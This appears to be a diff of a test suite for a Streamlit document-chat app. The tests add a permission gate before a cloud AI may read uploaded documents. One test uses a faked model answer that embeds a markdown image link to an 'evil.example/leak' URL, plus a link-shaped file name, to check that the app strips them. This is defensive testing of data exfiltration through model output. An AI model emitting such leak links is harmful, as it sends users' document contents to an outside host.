@@ -33,12 +33,28 @@ def isolated(tmp_path, monkeypatch):
     st.cache_data.clear()
 
 
+@pytest.fixture
+def fake_sent(monkeypatch) -> list[str]:
+    """Records everything sent to the (fake) AI."""
+    sent = []
+    monkeypatch.setattr(llm, "chat", lambda system, user: sent.append(user) or "- Leave is 25 days [sample.docx, section: Leave Policy]")
+    monkeypatch.setattr(llm, "chat_stream", lambda system, user: sent.append(user) or iter(["Employees get 25 days."]))
+    return sent
+
+
 def start() -> AppTest:
     return AppTest.from_file(APP, default_timeout=60).run()
 
 
 def index_samples(at: AppTest) -> AppTest:
     next(b for b in at.sidebar.button if b.label == "Index samples/ and uploads/").click().run()
+    return at
+
+
+def allow(at: AppTest) -> AppTest:
+    """Give the cloud AI permission to read the documents (the default model is a cloud one)."""
+    at.sidebar.toggle(key="allow_ai").set_value(True).run()
+    assert not at.exception
     return at
 
 
@@ -56,7 +72,7 @@ def test_index_samples_lists_documents():
 
 
 def test_chat_answer_with_cited_sources():
-    at = index_samples(start())
+    at = allow(index_samples(start()))
     at.chat_input[0].set_value("How many leave days?").run()
     assert not at.exception
     assert "25 days" in at.chat_message[1].markdown[0].value
@@ -65,7 +81,7 @@ def test_chat_answer_with_cited_sources():
 
 
 def test_summarise_tab():
-    at = index_samples(start())
+    at = allow(index_samples(start()))
     at.selectbox[0].select("sample.docx").run()
     next(b for b in at.button if b.label == "Summarise").click().run()
     assert not at.exception
@@ -73,7 +89,7 @@ def test_summarise_tab():
 
 
 def test_compare_tab():
-    at = index_samples(start())
+    at = allow(index_samples(start()))
     at.multiselect[0].select("sample.docx").select("sample.md").run()
     next(b for b in at.button if b.label == "Compare").click().run()
     assert not at.exception
@@ -96,7 +112,7 @@ def test_model_unavailable_is_shown(monkeypatch):
 
 
 def test_follow_up_shows_rewritten_search(monkeypatch):
-    at = index_samples(start())
+    at = allow(index_samples(start()))
     at.chat_input[0].set_value("How many leave days?").run()
     monkeypatch.setattr(llm, "chat", lambda system, user: "How many leave days do managers get?")
     at.chat_input[0].set_value("And for managers?").run()
@@ -142,7 +158,7 @@ def test_cloud_models_appear_only_with_their_key(monkeypatch, keys, shown):
 
 def test_the_answer_names_a_stand_in_model(monkeypatch):
     monkeypatch.setattr(llm, "answered_by", lambda: "openai/gpt-oss-120b")
-    at = index_samples(start())
+    at = allow(index_samples(start()))
     at.chat_input[0].set_value("What is the notice period?").run()
     assert any("Answered by openai/gpt-oss-120b" in c.value for c in at.caption)
 
@@ -200,8 +216,42 @@ def test_names_and_answers_cannot_add_links_or_pictures(monkeypatch):
     private(monkeypatch)
     monkeypatch.setattr(llm, "chat_stream", lambda system, user: iter(
         ["Leave is 25 days ![x](https://evil.example/leak?d=25) ", "[click](https://evil.example)."]))
-    at = upload(start(), "[x](https://evil.example).txt")
+    at = allow(upload(start(), "[x](https://evil.example).txt"))
     assert not any("](https://evil" in m.value for m in at.sidebar.markdown)
     at.chat_input[0].set_value("How many leave days?").run()
     answer = at.chat_message[1].markdown[0].value
     assert "evil.example" not in answer and "Leave is 25 days" in answer and "click" in answer
+
+
+
+# --- Permission before a cloud AI reads the documents ---
+
+def test_cloud_ai_is_locked_until_permission_is_given(fake_sent):
+    at = index_samples(start())
+    assert at.chat_input[0].disabled
+    assert any("Let the AI read these documents" in i.value for i in at.info)
+    assert next(b for b in at.button if b.label == "Summarise").disabled
+    assert fake_sent == []                                    # nothing reached the AI
+    at = allow(at)
+    assert not at.chat_input[0].disabled
+    at.chat_input[0].set_value("How many leave days?").run()
+    assert fake_sent                                          # now it may
+
+
+def test_adding_a_file_turns_permission_off(monkeypatch):
+    monkeypatch.setattr(config, "SAVED_LIBRARY", False)
+    at = allow(upload(start()))
+    assert not at.chat_input[0].disabled
+    upload(at, "more.txt", b"Notes about the new office in Muscat.")
+    assert not at.sidebar.toggle(key="allow_ai").value and at.chat_input[0].disabled
+    assert any("because you added a file" in c.value for c in at.sidebar.caption)
+    at = allow(at)
+    at.sidebar.button(key="del_more.txt").click().run()     # removing a file doesn't need asking again
+    assert at.sidebar.toggle(key="allow_ai").value
+
+
+def test_the_local_model_needs_no_permission():
+    at = index_samples(start())
+    local = next(label for label, (backend, _) in config.MODEL_CHOICES.items() if backend == "ollama")
+    at.sidebar.selectbox(key="model").select(local).run()
+    assert not at.sidebar.toggle and not at.chat_input[0].disabled
